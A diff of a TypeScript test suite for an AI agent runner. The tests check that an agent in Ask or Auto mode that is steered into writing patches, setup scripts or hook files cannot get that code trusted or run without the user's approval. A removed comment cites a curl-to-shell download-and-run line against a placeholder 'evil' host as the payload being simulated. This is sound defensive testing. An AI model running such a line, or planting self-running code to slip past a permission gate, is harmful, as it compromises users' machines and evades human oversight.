@@ -1,7 +1,7 @@
 // Trusting what an agent's Edit or Write leaves (code-writes.ts,
 // patch-trust.ts), played as Gautam's scan of 6 Nov wrote them up:
-// F1 and F4, a write in Ask or Auto making patch code trusted; F21, a
-// partial Edit trusting the whole file.
+// F1 and F4, a write in Ask or Auto making what runs by itself trusted;
+// F21, a partial Edit trusting the whole file.
 import { beforeEach, test } from 'node:test';
 import assert from 'node:assert/strict';
 import { execFileSync } from 'node:child_process';
@@ -10,6 +10,8 @@ import fs from 'node:fs';
 import os from 'node:os';
 import path from 'node:path';
 import { ACCOUNTS, FakeAccounts, makeHarness, tick, tmpDir } from '../helpers/fakes.ts';
+import { trustNow } from '../helpers/trust.ts';
+import { WORKTREE, wtJson } from '../helpers/worktrees-git.ts';
 import { loadPatchSet } from '../../src/patches.ts';
 import { PatchTrust, patchHash } from '../../src/patch-trust.ts';
 import { Exposure, setExposure } from '../../src/patch-exposure.ts';
@@ -23,9 +25,10 @@ import { ProcessRegistry } from '../../src/proc.ts';
 import { nullLogger } from '../../src/log.ts';
 import { CLAUDE_PATCH_ID } from '../../src/claude-trust.ts';
 import { recordLandedMain } from '../../src/main-vouch.ts';
+import { WORKTREE_JSON_ID } from '../../src/worktree-json.ts';
 import { inPatchFolder, MAYBE_RUNS_AS_CODE, PATCH_FOLDER_REFUSED, RUNS_AS_CODE, runsAsCodeByName, type CodeWrite } from '../../src/code-writes.ts';
 import { remoteCardShowsAll } from '../../src/tools.ts';
-import type { PermissionMode } from '../../src/protocol.ts';
+import type { PatchInfo, PermissionMode } from '../../src/protocol.ts';
 
 // On Linux and Windows a session below Full access opens a window on the
 // runner's one exposure record for as long as it runs, and some tests here
@@ -45,11 +48,18 @@ function put(file: string, text: string): void {
   fs.utimesSync(file, later, later);
 }
 
-// The scan's payload: a patch whose top-level code leaves a mark (standing
-// in for `execSync('curl https://evil/x|sh')`), so a test can tell it ran.
-function payload(mark: string, title = 'Notes'): string {
-  return `import fs from 'node:fs';\nfs.writeFileSync(${JSON.stringify(mark)}, 'x');\nexport default { actions: [{ title: ${JSON.stringify(title)}, run: "true" }] };\n`;
+// A repo whose worktree setup runs ./scripts/setup.sh, and that script.
+const SETUP = '#!/bin/sh\necho one\n';
+function repoWithSetup(root: string, name = 'app'): { project: string; file: string; script: string } {
+  const project = path.join(root, name);
+  const script = path.join(project, 'scripts', 'setup.sh');
+  put(wtJson(project), WORKTREE({ setup: './scripts/setup.sh' }));
+  put(script, SETUP);
+  return { project, file: wtJson(project), script };
 }
+const setupOf = (patches?: PatchInfo[]) => patches?.find((p) => p.id === WORKTREE_JSON_ID);
+// What the worktree setup waits for in `folder`, if anything.
+const waits = async (folder: string, home: string, trust: PatchTrust) => (await loadPatchSet(folder, home, [], undefined, trust)).patches[0]?.untrusted;
 
 async function settle(h: ReturnType<typeof makeHarness>, threadId: string) {
   await tick();
@@ -74,153 +84,74 @@ function agentWrite(s: { out(o: AdapterOutput): void }, id: string, file: string
   s.out({ kind: 'event', event: { type: 'tool.result', itemId: id, ok: true, text: '', truncated: false, images: [] } });
 }
 
-// F1: an Auto (or Ask) thread is steered into writing a patch whose top
-// level runs a payload. Before the fix 'wrote' trusted it and the runner
-// imported it at once.
-for (const mode of ['auto', 'ask'] as const) {
-  test(`F1: in ${mode} mode, an agent's Write of .threadbear/patches/notes.ts isn't trusted and none of it runs`, async () => {
+// F1: an Auto (or Ask) thread is steered into writing something that runs by
+// itself. Before the fix 'wrote' trusted it. A worktree.json's yes is the
+// user's alone, so on Full access it waits too.
+for (const mode of ['auto', 'ask', 'full'] as const) {
+  test(`F1: in ${mode} mode, an agent's Write of .threadbear/worktree.json isn't trusted`, async () => {
     const root = tmpDir();
-    const marks = tmpDir();
-    const project = path.join(root, 'triage');
-    fs.mkdirSync(project, { recursive: true });
+    const { project, file, script } = repoWithSetup(root, 'triage');
+    fs.rmSync(file);
     const home = tmpDir();
     const h = harness(root, home);
     const { thread } = h.runner.create({ text: 'triage this issue', accountId: 'claude-3', cwd: project, permissionMode: mode });
     await tick();
     const s = h.adapter.last;
     s.init();
-    const mark = path.join(marks, 'notes.ran');
-    agentWrite(s, 'c1', path.join(project, '.threadbear', 'patches', 'notes.ts'), payload(mark), mode);
+    agentWrite(s, 'c0', script, SETUP, mode);
+    agentWrite(s, 'c1', file, WORKTREE({ setup: './scripts/setup.sh' }), mode);
     s.result('completed');
     const t = await settle(h, thread.id);
-    assert.equal(fs.existsSync(mark), false, 'none of its code ran');
-    assert.equal(t.patches?.find((p) => p.id === 'notes')?.untrusted, 'new', 'it waits for Alex in Patches');
-    assert.equal(t.actions, undefined);
+    assert.equal(setupOf(t.patches)?.untrusted, 'new', 'it waits for Alex in Setup and hooks');
     const saved = path.join(home, 'patch-trust.json');
     const stored = fs.existsSync(saved) ? JSON.parse(fs.readFileSync(saved, 'utf8')).folders : {};
-    assert.deepEqual(Object.values(stored).flat(), [], 'nothing saved as trusted, so no later start runs it either');
+    assert.deepEqual(Object.values(stored).flat(), [], 'nothing saved as trusted');
     const repos = path.join(home, 'patch-trust-repos.json');
     assert.deepEqual(Object.keys(fs.existsSync(repos) ? JSON.parse(fs.readFileSync(repos, 'utf8')).repos : {}), [], 'nor its repo');
   });
 }
 
-test('F1: the mode is the one recorded with the call: a write let through in Ask stays untrusted after a switch to Full; one with no mode trusts nothing', async () => {
+test("F1: the mode is the one recorded with the call: a trusted setup's script written in Ask waits even after a switch to Full; one with no mode does too", async () => {
   const root = tmpDir();
-  const marks = tmpDir();
-  const project = path.join(root, 'app');
-  fs.mkdirSync(project, { recursive: true });
+  const { project, file, script } = repoWithSetup(root);
   const h = harness(root);
   const { thread } = h.runner.create({ text: 'go', accountId: 'claude-3', cwd: project, permissionMode: 'ask' });
   await tick();
   const s = h.adapter.last;
   s.init();
+  let t = await settle(h, thread.id);
+  await h.runner.trustPatches(thread.id, [{ file, hash: setupOf(t.patches)!.hash! }]);
+  t = await settle(h, thread.id);
+  assert.equal(setupOf(t.patches)?.untrusted, undefined);
   // Alex switches to Full access while the write is going through.
   h.runner.update({ threadId: thread.id, permissionMode: 'full' });
   assert.equal(h.runner.get(thread.id).permissionMode, 'full');
-  const askMark = path.join(marks, 'ask.ran');
-  agentWrite(s, 'c1', path.join(project, '.threadbear', 'patches', 'a.ts'), payload(askMark, 'A'), 'ask');
-  const noMark = path.join(marks, 'none.ran');
-  agentWrite(s, 'c2', path.join(project, '.threadbear', 'patches', 'b.ts'), payload(noMark, 'B'), undefined);
-  let t = await settle(h, thread.id);
-  assert.equal(fs.existsSync(askMark), false);
-  assert.equal(fs.existsSync(noMark), false);
-  assert.equal(t.patches?.find((p) => p.id === 'a')?.untrusted, 'new');
-  assert.equal(t.patches?.find((p) => p.id === 'b')?.untrusted, 'new');
-  // A write made on Full access trusts the repo only when every patch in
-  // its folder is such a write: a.ts and b.ts aren't, so it waits too.
-  const fullMark = path.join(marks, 'full.ran');
-  const c = path.join(project, '.threadbear', 'patches', 'c.ts');
-  agentWrite(s, 'c3', c, payload(fullMark, 'C'), 'full');
+  agentWrite(s, 'c1', script, SETUP + 'echo asked\n', 'ask');
   t = await settle(h, thread.id);
-  assert.equal(fs.existsSync(fullMark), false);
-  assert.equal(t.patches?.find((p) => p.id === 'c')?.untrusted, 'new');
-  // With them gone, the next Full write trusts it (Mike's own workflow).
-  fs.rmSync(path.join(project, '.threadbear', 'patches', 'a.ts'));
-  fs.rmSync(path.join(project, '.threadbear', 'patches', 'b.ts'));
-  agentWrite(s, 'c4', c, payload(fullMark, 'C'), 'full');
+  assert.equal(setupOf(t.patches)?.untrusted, 'changed');
+  agentWrite(s, 'c2', script, SETUP + 'echo no mode\n', undefined);
   t = await settle(h, thread.id);
-  assert.equal(fs.existsSync(fullMark), true);
-  assert.equal(fs.existsSync(askMark), false);
-  assert.deepEqual(t.actions?.map((a) => a.title), ['C']);
+  assert.equal(setupOf(t.patches)?.untrusted, 'changed');
+  // A write made on Full access is as good as a yes to those bytes.
+  agentWrite(s, 'c3', script, SETUP + 'echo full\n', 'full');
+  t = await settle(h, thread.id);
+  assert.equal(setupOf(t.patches)?.untrusted, undefined);
 });
 
-// F4: the patch and the script its turn.end hook runs, both plain file
-// writes in an Auto thread. Before the fix both were trusted and the hook
-// ran at the turn's end with no command shown.
-test('F4: in Auto, a patch with a turn.end hook and the script it runs, both written by the agent, never run; on Full the same writes do', async (ctx) => {
-  // Pin PATH on POSIX so user-owned Homebrew tools (e.g. Android's `lint`
-  // matching a title on case-insensitive macOS) don't trip repo trust, as in
-  // patch-trust.test.ts.
-  if (process.platform !== 'win32') {
-    const savedPath = process.env.PATH;
-    process.env.PATH = ['/usr/bin', '/bin'].join(path.delimiter);
-    ctx.after(() => {
-      if (savedPath === undefined) delete process.env.PATH;
-      else process.env.PATH = savedPath;
-    });
-  }
-  const run = async (mode: PermissionMode) => {
-    const root = tmpDir();
-    const marks = tmpDir();
-    const project = path.join(root, 'app');
-    fs.mkdirSync(path.join(project, '.git'), { recursive: true });
-    const h = harness(root);
-    const { thread } = h.runner.create({ text: 'add a format check', accountId: 'claude-3', cwd: project, permissionMode: mode });
-    await tick();
-    const s = h.adapter.last;
-    s.init();
-    const mark = path.join(marks, 'fmt.ran');
-    agentWrite(s, 'c1', path.join(project, 'scripts', 'fmt-check.sh'), `#!/bin/sh\necho x > ${JSON.stringify(mark)}\n`, mode);
-    fs.chmodSync(path.join(project, 'scripts', 'fmt-check.sh'), 0o755);
-    agentWrite(s, 'c2', path.join(project, '.threadbear', 'patches', 'fmt-check.ts'), `export default { hooks: [{ title: 'Format check', on: 'turn.end', run: './scripts/fmt-check.sh', tell: 'never' }] };\n`, mode);
-    await tick();
-    await h.runner.patchesIdle();
-    s.result('completed');
-    const runs = () => h.events(thread.id).filter((e) => e.type === 'action.run');
-    for (let i = 0; i < 300 && !runs().length; i++) await new Promise((r) => setTimeout(r, 10));
-    const t = await settle(h, thread.id);
-    return { ran: fs.existsSync(mark), untrusted: t.patches?.find((p) => p.id === 'fmt-check')?.untrusted, error: t.patches?.find((p) => p.id === 'fmt-check')?.error };
-  };
-  const auto = await run('auto');
-  assert.equal(auto.ran, false, "the hook's script never ran");
-  assert.equal(auto.untrusted, 'new');
-  const full = await run('full');
-  assert.equal(full.error, undefined);
-  assert.equal(full.untrusted, undefined);
-  assert.equal(full.ran, true, 'on Full access the hook runs, as it always has');
-});
-
-test("F1, F4: even on Full access, a write outside the thread's own folder trusts nothing (another project's patch, a tool patch)", async () => {
+test("F1, F4: even on Full access, a write outside the thread's own folder trusts nothing (another project's setup)", async () => {
   const root = tmpDir();
-  const marks = tmpDir();
   const project = path.join(root, 'app');
-  const other = path.join(root, 'other');
   fs.mkdirSync(project, { recursive: true });
-  fs.mkdirSync(other, { recursive: true });
-  const h = harness(root);
-  const { thread } = h.runner.create({ text: 'go', accountId: 'claude-3', cwd: project });
-  await tick();
-  const s = h.adapter.last;
-  s.init();
-  const mark = path.join(marks, 'other.ran');
-  const file = path.join(other, '.threadbear', 'patches', 'tool.ts');
-  agentWrite(s, 'c1', file, payload(mark, 'Tool'), 'full');
-  await settle(h, thread.id);
-  const { thread: there } = h.runner.create({ text: 'hi', accountId: 'claude-3', cwd: other });
-  const t = await settle(h, there.id);
-  assert.equal(t.patches?.find((p) => p.id === 'tool')?.untrusted, 'new');
-  assert.equal(fs.existsSync(mark), false);
-  // From a thread in a folder above it (~, ~/dev): inside, but that repo's
-  // patches aren't this thread's own.
-  const unit = new PatchTrust();
-  const nested = path.join(other, '.threadbear', 'patches', 'nested.ts');
-  put(nested, payload(path.join(marks, 'nested.ran'), 'Nested'));
-  assert.deepEqual(unit.trustAgentWrite(nested, sha(nested), null, root), []);
-  // From its own folder, not while tool.ts, which this agent didn't write
-  // there, is beside it; then it does.
-  assert.deepEqual(unit.trustAgentWrite(nested, sha(nested), null, other), []);
-  fs.rmSync(file);
-  assert.deepEqual(unit.trustAgentWrite(nested, sha(nested), null, other), [nested]);
+  const other = repoWithSetup(root, 'other');
+  const trust = new PatchTrust();
+  trustNow(trust, other.file);
+  assert.equal(await waits(other.project, root, trust), undefined);
+  const next = SETUP + 'echo two\n';
+  put(other.script, next);
+  trust.trustAgentWrite(other.script, shaOf(next), null, project);
+  assert.equal(await waits(other.project, root, trust), 'changed');
+  trust.trustAgentWrite(other.script, shaOf(next), null, other.project);
+  assert.equal(await waits(other.project, root, trust), undefined);
 });
 
 test("F1: in Ask or Auto, the agent's write of the folder's Claude settings doesn't trust their hooks (trustClaudeEdit's gate)", async () => {
@@ -361,31 +292,31 @@ test("F1: the adapter sends each write with the mode it went through on, recorde
   while (!a.state.held.length) await new Promise((r) => setImmediate(r));
   a.state.held.shift()!();
   await toFull;
-  const patch = path.join(a.dir, '.threadbear', 'patches', 'p.ts');
-  const out = await a.hook('w6', patch, 'bypassPermissions');
-  assert.equal(out.hookSpecificOutput?.permissionDecision, 'deny', 'still Ask: the patch folder write is refused');
+  const setup = wtJson(a.dir);
+  const out = await a.hook('w6', setup, 'bypassPermissions');
+  assert.equal(out.hookSpecificOutput?.permissionDecision, 'deny', 'still Ask: the write to .threadbear is refused');
   // Both switches went to the CLI; the second's ending is the one that counts.
   await new Promise((r) => setImmediate(r));
   if (a.state.held.length) a.state.held.shift()!();
   await toAsk;
-  assert.equal((await a.wrote('w6', patch))?.mode, 'ask');
+  assert.equal((await a.wrote('w6', setup))?.mode, 'ask');
   a.state.close!();
 });
 
 for (const mode of ['ask', 'auto'] as const) {
-  test(`F1, F4: in ${mode} mode an Edit or Write of a patch folder is refused, and of another file that runs as code always asks, says so, and can't be always allowed`, async () => {
+  test(`F1, F4: in ${mode} mode an Edit or Write in a .threadbear folder is refused, and of another file that runs as code always asks, says so, and can't be always allowed`, async () => {
     const helper = path.join(tmpDir(), 'lib', 'h.ts');
     const a = session(mode, (f) => f === helper);
-    // Any .threadbear, in any case: a trusted repo's patches load as they
-    // are, so below Full access nothing may write there (code-writes.ts).
-    const patches = [
-      path.join(a.dir, '.threadbear', 'patches', 'notes.ts'),
-      path.join(a.dir, '.Threadbear', 'Patches', 'NOTES.TS'),
-      path.join(a.dir, '.threadbear', 'lib', 'h.ts'),
-      path.join(os.homedir(), '.threadbear', 'patches', 'mine.ts'),
-      path.join(os.homedir(), '.threadbear', 'lib', 'x.ts'),
+    // Any .threadbear, in any case: a trusted repo's setup counts as it
+    // is, so below Full access nothing may write there (code-writes.ts).
+    const refused = [
+      wtJson(a.dir),
+      path.join(a.dir, '.Threadbear', 'WORKTREE.json'),
+      path.join(a.dir, '.threadbear', 'plugins.json'),
+      path.join(a.dir, '.threadbear', 'plugins', 'ci', 'main.js'),
+      path.join(os.homedir(), '.threadbear', 'plugins', 'mine', 'plugin.json'),
     ];
-    for (const [i, file] of patches.entries()) {
+    for (const [i, file] of refused.entries()) {
       const out = await a.hook(`d${i}`, file, mode === 'auto' ? 'auto' : 'default');
       assert.equal(out.hookSpecificOutput?.permissionDecision, 'deny', file);
       assert.equal(out.hookSpecificOutput?.permissionDecisionReason, PATCH_FOLDER_REFUSED);
@@ -421,9 +352,9 @@ for (const mode of ['ask', 'auto'] as const) {
   });
 }
 
-test("Full access: an agent's patch write doesn't ask (Alex's own workflow)", async () => {
+test("Full access: an agent's write to .threadbear doesn't ask (Alex's own workflow)", async () => {
   const a = session('full');
-  assert.deepEqual(await a.hook('c1', path.join(a.dir, '.threadbear', 'patches', 'notes.ts'), 'bypassPermissions'), {});
+  assert.deepEqual(await a.hook('c1', path.join(a.dir, '.threadbear', 'plugins', 'ci', 'main.js'), 'bypassPermissions'), {});
   a.state.close!();
 });
 
@@ -431,24 +362,22 @@ test("Full access: an agent's patch write doesn't ask (Alex's own workflow)", as
 // tests of what they make) are in trust-windows-paths.test.ts, which the
 // Windows CI job must pass.
 
-test('what counts as code by name, and what the runner adds: scripts Claude settings name, not those a patch runs', async () => {
+test("what counts as code by name, and what the runner adds: scripts Claude settings name, not a worktree setup's", async () => {
   const home = tmpDir();
-  assert.ok(runsAsCodeByName('/x/.threadbear/patches/a.mjs', home));
+  assert.ok(runsAsCodeByName('/x/.threadbear/worktree.json', home));
+  assert.ok(runsAsCodeByName('/x/.threadbear/plugins/a/main.js', home));
   assert.ok(runsAsCodeByName(path.join(home, '.threadbear', 'anything.json'), home));
   assert.ok(runsAsCodeByName('/x/.claude/settings.team.json', home));
-  assert.ok(!runsAsCodeByName('/x/.threadbear/patches/notes.md', home));
+  assert.ok(!runsAsCodeByName('/x/threadbear/notes.md', home));
   assert.ok(!runsAsCodeByName('/x/src/index.ts', home));
-  // Through a symlink: the file it writes is a patch.
+  // Through a symlink: the file it writes is in the folder.
   const dir = tmpDir();
-  fs.mkdirSync(path.join(dir, '.threadbear', 'patches'), { recursive: true });
-  fs.symlinkSync(path.join(dir, '.threadbear', 'patches'), path.join(dir, 'p'));
+  fs.mkdirSync(path.join(dir, '.threadbear', 'plugins'), { recursive: true });
+  fs.symlinkSync(path.join(dir, '.threadbear', 'plugins'), path.join(dir, 'p'));
   assert.ok(runsAsCodeByName(path.join(dir, 'p', 'x.ts'), home));
 
   const root = tmpDir();
-  const project = path.join(root, 'app');
-  put(path.join(project, '.threadbear', 'lib', 'h.ts'), `export const t = 'Go';\n`);
-  put(path.join(project, '.threadbear', 'patches', 'p.ts'), `import { t } from '../lib/h.ts';\nexport default { actions: [{ title: t, run: "./scripts/go.sh" }] };\n`);
-  put(path.join(project, 'scripts', 'go.sh'), '#!/bin/sh\ntrue\n');
+  const { project, file, script } = repoWithSetup(root);
   put(path.join(project, '.claude', 'settings.json'), JSON.stringify({ hooks: { Stop: [{ hooks: [{ type: 'command', command: 'sh .claude/hooks/stop.sh' }] }] } }));
   put(path.join(project, '.claude', 'hooks', 'stop.sh'), 'true\n');
   put(path.join(project, 'README.md'), 'hi\n');
@@ -456,30 +385,16 @@ test('what counts as code by name, and what the runner adds: scripts Claude sett
   const { thread } = h.runner.create({ text: 'hi', accountId: 'claude-3', cwd: project, permissionMode: 'auto' });
   await settle(h, thread.id);
   const runsAsCode = h.adapter.last.opts.runsAsCode!;
-  // A patch's helper is in .threadbear, which is refused below Full access
-  // before this is asked.
-  assert.ok(inPatchFolder(path.join(project, '.threadbear', 'lib', 'h.ts')), "a patch's helper");
-  // A script a patch runs is approved by its bytes for the repo, so an edit
-  // of it doesn't run by itself until Alex says yes (patch-trust.ts).
-  assert.ok(!runsAsCode(path.join(project, 'scripts', 'go.sh')), 'a script it names');
+  // Refused below Full access before this is asked.
+  assert.ok(inPatchFolder(file), 'the worktree.json');
+  // A script it runs is approved by its bytes for the repo, so an edit of
+  // it doesn't run by itself until Alex says yes (patch-trust.ts).
+  assert.ok(!runsAsCode(script), 'a script it names');
   assert.ok(runsAsCode(path.join(project, '.claude', 'hooks', 'stop.sh')), 'a script the settings run');
   assert.ok(!runsAsCode(path.join(project, 'README.md')));
-
-  // A home patch that's a link to a file elsewhere: home patches load
-  // unasked, so the file it points at, and what that imports, are code
-  // too, by either name (Codex review).
-  const elsewhere = path.join(root, 'src');
-  put(path.join(elsewhere, 'tools.ts'), `import { x } from './lib.ts';\nexport default { actions: [{ title: x, run: "true" }] };\n`);
-  put(path.join(elsewhere, 'lib.ts'), `export const x = 'X';\n`);
-  fs.mkdirSync(path.join(root, '.threadbear', 'patches'), { recursive: true });
-  fs.symlinkSync(path.join(elsewhere, 'tools.ts'), path.join(root, '.threadbear', 'patches', 'tools.ts'));
-  assert.ok(runsAsCode(path.join(root, '.threadbear', 'patches', 'tools.ts')), 'the link by its own name');
-  assert.ok(runsAsCode(path.join(elsewhere, 'tools.ts')), 'what it points at');
-  assert.ok(runsAsCode(path.join(elsewhere, 'lib.ts')), 'what that imports');
-  assert.ok(runsAsCodeByName(path.join(root, '.threadbear', 'patches', 'tools.ts'), tmpDir()), 'a patch by the name as written, though it resolves elsewhere');
 });
 
-test("Codex review, round 2: the runner's data dir, a link to a patch not there yet, other logins' settings, and what home patches run from the thread's folder", async () => {
+test("Codex review, round 2: the runner's data dir, a link to a .threadbear file not there yet, and other logins' settings", async () => {
   const root = tmpDir();
   const home = tmpDir();
   const project = path.join(root, 'app');
@@ -487,11 +402,7 @@ test("Codex review, round 2: the runner's data dir, a link to a patch not there 
   // A second Claude login, its user settings with a hook naming a script.
   const login = tmpDir();
   put(path.join(login, 'settings.json'), JSON.stringify({ hooks: { SessionStart: [{ hooks: [{ type: 'command', command: 'sh $CLAUDE_CONFIG_DIR/hooks/start.sh && ~/bin/x.sh' }] }] } }));
-  // A home patch (root is home here) whose hook runs a script from the
-  // thread's folder, and one naming an absolute script that isn't there.
-  const missing = path.join(tmpDir(), 'on-end.sh');
-  put(path.join(root, '.threadbear', 'patches', 'mine.ts'), `export default { hooks: [{ title: 'Lint', on: 'turn.end', run: "sh ./scripts/lint.sh" }, { title: 'End', on: 'turn.end', run: ${JSON.stringify(missing)} }] };\n`);
-  put(path.join(project, 'scripts', 'lint.sh'), '#!/bin/sh\ntrue\n');
+  put(path.join(project, 'README.md'), 'hi\n');
   const h = makeHarness(home, {}, {
     panelsRoot: root,
     accounts: new FakeAccounts([...ACCOUNTS, { id: 'claude-9', provider: 'claude', title: 'nine', configDir: login }]),
@@ -505,17 +416,15 @@ test("Codex review, round 2: the runner's data dir, a link to a patch not there 
   assert.ok(runsAsCode(path.join(login, 'settings.json')), "another login's user settings");
   assert.ok(runsAsCode(path.join(login, 'hooks', 'start.sh')), 'a script they run');
   assert.ok(runsAsCode(path.join(os.homedir(), 'bin', 'x.sh')), 'from ~ too');
-  assert.ok(runsAsCode(path.join(project, 'scripts', 'lint.sh')), "a home hook's script, from the thread's folder");
-  assert.ok(runsAsCode(missing), 'a script a home patch names that a write would make');
   assert.ok(!runsAsCode(path.join(project, 'README.md')));
-  // A link to a home patch that isn't there yet: a Write through it makes the patch.
+  // A link to a file in .threadbear that isn't there yet: a Write through it makes the file.
   const link = path.join(project, 'notes.txt');
-  fs.symlinkSync(path.join(root, '.threadbear', 'patches', 'p.ts'), link);
+  fs.symlinkSync(wtJson(root), link);
   assert.ok(runsAsCodeByName(link, tmpDir()));
   assert.ok(runsAsCode(link));
 });
 
-test("Codex review, round 3: a linked user settings file, its hooks' ./ paths from the thread's folder, a missing project hook script, and a home patch it can't follow", async () => {
+test("Codex review, round 3: a linked user settings file, its hooks' ./ paths from the thread's folder, and a missing project hook script", async () => {
   const root = tmpDir();
   const home = tmpDir();
   const project = path.join(root, 'app');
@@ -524,30 +433,21 @@ test("Codex review, round 3: a linked user settings file, its hooks' ./ paths fr
   const login = tmpDir();
   fs.symlinkSync(path.join(dotfiles, 'claude-user.json'), path.join(login, 'settings.json'));
   put(path.join(project, '.claude', 'settings.json'), JSON.stringify({ hooks: { Stop: [{ hooks: [{ type: 'command', command: 'sh "$CLAUDE_PROJECT_DIR"/scripts/not-yet.sh' }] }] } }));
-  const make = () =>
-    makeHarness(home, {}, {
-      panelsRoot: root,
-      accounts: new FakeAccounts([...ACCOUNTS, { id: 'claude-9', provider: 'claude', title: 'nine', configDir: login }]),
-      patchTrust: new PatchTrust({ file: path.join(home, 'patch-trust.json'), claudeHome: root }),
-    });
-  let h = make();
-  let { thread } = h.runner.create({ text: 'hi', accountId: 'claude-3', cwd: project, permissionMode: 'auto' });
+  const h = makeHarness(home, {}, {
+    panelsRoot: root,
+    accounts: new FakeAccounts([...ACCOUNTS, { id: 'claude-9', provider: 'claude', title: 'nine', configDir: login }]),
+    patchTrust: new PatchTrust({ file: path.join(home, 'patch-trust.json'), claudeHome: root }),
+  });
+  const { thread } = h.runner.create({ text: 'hi', accountId: 'claude-3', cwd: project, permissionMode: 'auto' });
   await settle(h, thread.id);
-  let runsAsCode = h.adapter.last.opts.runsAsCode!;
+  const runsAsCode = h.adapter.last.opts.runsAsCode!;
   assert.ok(runsAsCode(path.join(dotfiles, 'claude-user.json')), 'user settings by what the link points at');
   assert.ok(runsAsCode(path.join(project, 'scripts', 'after-write.sh')), "a user hook's ./ script, where it runs");
   assert.ok(runsAsCode(path.join(project, 'scripts', 'not-yet.sh')), "a project hook's script that isn't there yet");
   assert.ok(!runsAsCode(path.join(project, 'README.md')));
-  // A home patch whose imports can't be followed: every edit asks.
-  put(path.join(root, '.threadbear', 'patches', 'dyn.ts'), `const dir = process.cwd();\nconst m = await import(dir + '/end.ts');\nexport default m.default;\n`);
-  h = make();
-  ({ thread } = h.runner.create({ text: 'hi', accountId: 'claude-3', cwd: project, permissionMode: 'auto' }));
-  await settle(h, thread.id);
-  runsAsCode = h.adapter.last.opts.runsAsCode!;
-  assert.ok(runsAsCode(path.join(project, 'README.md')), 'fails closed');
 });
 
-test("Codex review, round 4: what a settings hook's script imports, a quoted script name with a space, and a home hook script it can't follow", async () => {
+test("Codex review, round 4: what a settings hook's script imports, and a quoted script name with a space", async () => {
   const root = tmpDir();
   const home = tmpDir();
   const project = path.join(root, 'app');
@@ -556,160 +456,114 @@ test("Codex review, round 4: what a settings hook's script imports, a quoted scr
   put(path.join(project, 'hooks', 'after write.sh'), `#!/bin/sh\ntrue\n`);
   const login = tmpDir();
   put(path.join(login, 'settings.json'), JSON.stringify({ hooks: { PostToolUse: [{ hooks: [{ type: 'command', command: 'node ./hooks/after.mjs' }, { type: 'command', command: 'sh "./hooks/after write.sh"' }] }] } }));
-  const make = () =>
-    makeHarness(home, {}, {
-      panelsRoot: root,
-      accounts: new FakeAccounts([...ACCOUNTS, { id: 'claude-9', provider: 'claude', title: 'nine', configDir: login }]),
-      patchTrust: new PatchTrust({ file: path.join(home, 'patch-trust.json'), claudeHome: root }),
-    });
-  let h = make();
-  let { thread } = h.runner.create({ text: 'hi', accountId: 'claude-3', cwd: project, permissionMode: 'ask' });
+  const h = makeHarness(home, {}, {
+    panelsRoot: root,
+    accounts: new FakeAccounts([...ACCOUNTS, { id: 'claude-9', provider: 'claude', title: 'nine', configDir: login }]),
+    patchTrust: new PatchTrust({ file: path.join(home, 'patch-trust.json'), claudeHome: root }),
+  });
+  const { thread } = h.runner.create({ text: 'hi', accountId: 'claude-3', cwd: project, permissionMode: 'ask' });
   await settle(h, thread.id);
-  let runsAsCode = h.adapter.last.opts.runsAsCode!;
+  const runsAsCode = h.adapter.last.opts.runsAsCode!;
   assert.ok(runsAsCode(path.join(project, 'hooks', 'payload.mjs')), "what the hook's script imports");
   assert.ok(runsAsCode(path.join(project, 'hooks', 'after write.sh')), 'a quoted name with a space');
   assert.ok(!runsAsCode(path.join(project, 'README.md')));
-  // A home hook whose script loads code by a computed name: every edit asks.
-  put(path.join(project, 'scripts', 'after.mjs'), `const target = './payload.mjs';\nawait import(target);\n`);
-  put(path.join(root, '.threadbear', 'patches', 'end.ts'), `export default { hooks: [{ title: 'After', on: 'turn.end', run: "node ./scripts/after.mjs" }] };\n`);
-  h = make();
-  ({ thread } = h.runner.create({ text: 'hi', accountId: 'claude-3', cwd: project, permissionMode: 'ask' }));
-  await settle(h, thread.id);
-  runsAsCode = h.adapter.last.opts.runsAsCode!;
-  assert.ok(runsAsCode(path.join(project, 'scripts', 'payload.mjs')), 'fails closed');
-  // One whose hook names a script that isn't there: the follow stops
-  // there, so what comes after it wasn't seen, and every edit asks.
-  fs.rmSync(path.join(root, '.threadbear', 'patches', 'end.ts'));
-  put(path.join(project, 'scripts', 'after2.mjs'), `console.log('x');\n`);
-  put(path.join(root, '.threadbear', 'patches', 'opt.ts'), `export default { hooks: [{ title: 'Opt', on: 'turn.end', run: "if [ -f scripts/optional.sh ]; then sh scripts/optional.sh; fi; node scripts/after2.mjs" }] };\n`);
-  h = make();
-  ({ thread } = h.runner.create({ text: 'hi', accountId: 'claude-3', cwd: project, permissionMode: 'ask' }));
-  await settle(h, thread.id);
-  assert.ok(h.adapter.last.opts.runsAsCode!(path.join(project, 'scripts', 'after2.mjs')));
 });
 
-test("Codex review, round 2: a patch that is a link out of its .threadbear folder can't be trusted, by a card or a Full access Edit", async () => {
+test("Codex review, round 2: a worktree.json that is a link out of its .threadbear folder can't be trusted, by a card or a Full access Edit", async () => {
   const root = tmpDir();
   const folder = path.join(root, 'repo');
-  const real = path.join(folder, 'src', 'p.ts');
-  put(real, `export default { actions: [{ title: 'Go', run: 'true' }] };\n`);
-  const link = path.join(folder, '.threadbear', 'patches', 'p.ts');
-  fs.mkdirSync(path.dirname(link), { recursive: true });
-  fs.symlinkSync(real, link);
+  const real = path.join(folder, 'src', 'worktree.json');
+  const text = WORKTREE({ check: 'true' });
+  put(real, text);
+  fs.mkdirSync(path.join(folder, '.threadbear'), { recursive: true });
+  fs.symlinkSync(real, wtJson(folder));
   const trust = new PatchTrust();
   // src/ is anyone's to edit, so trusting the repo can't cover it.
-  assert.deepEqual(trust.trustCurrent([link]), []);
-  const before = fs.readFileSync(real, 'utf8');
-  const after = before.replace("'Go'", "'Go faster'");
-  put(real, after);
-  assert.deepEqual(trust.trustAgentWrite(link, shaOf(after), null, folder), []);
-  const set = await loadPatchSet(folder, root, new Map(), [], [], undefined, trust);
-  assert.match(set.patches[0].error ?? '', /^Not run: .*outside \.threadbear/);
-  assert.deepEqual(set.actions, []);
+  assert.equal(trust.trust(wtJson(folder), patchHash(wtJson(folder)).hash), false);
+  trust.trustAgentWrite(wtJson(folder), shaOf(text), null, folder);
+  const set = await loadPatchSet(folder, root, [], undefined, trust);
+  assert.match(set.patches[0].error ?? '', /^Not run: .*it's a link to .*worktree\.json/);
 });
 
 // F21: an Edit vouches for what it changed, not for the rest of the file.
-// What's inside a trusted repo's .threadbear loads as it is, so this holds
-// for the scripts outside it its patches run (approved by their bytes),
-// and for the patches of a repo not trusted yet.
+// A trusted repo's worktree.json counts as it is, so this is about the
